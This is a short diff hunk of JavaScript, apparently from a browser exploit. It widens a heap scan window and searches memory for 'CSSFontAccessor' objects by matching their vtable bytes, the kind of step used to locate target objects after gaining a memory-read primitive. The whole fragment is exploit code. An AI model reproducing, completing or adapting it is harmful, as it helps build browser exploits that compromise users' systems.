@@ -164,7 +164,7 @@ function run(){
     // small local scan for all CSSFontAccessor objects (same vtable)
     var vtb=[]; for(var k=0;k<8;k++) vtb.push(Number((vt>>BigInt(8*k))&0xffn));
     var v0=vtb[0],v1=vtb[1],v2=vtb[2],v3=vtb[3],v4=vtb[4],v5=vtb[5],v6=vtb[6],v7=vtb[7];
-    var hs=hit.acc-0x3000n, he=hit.acc+0x3000n;
+    var hs=hit.acc-0x5000n, he=hit.acc+0x5000n;
     if(hs<0x200000000n) hs=0x200000000n;
     var cands=[]; var scanAddr=hs; var CH=768, STEP=760;
     while(scanAddr+BigInt(CH)<=he){
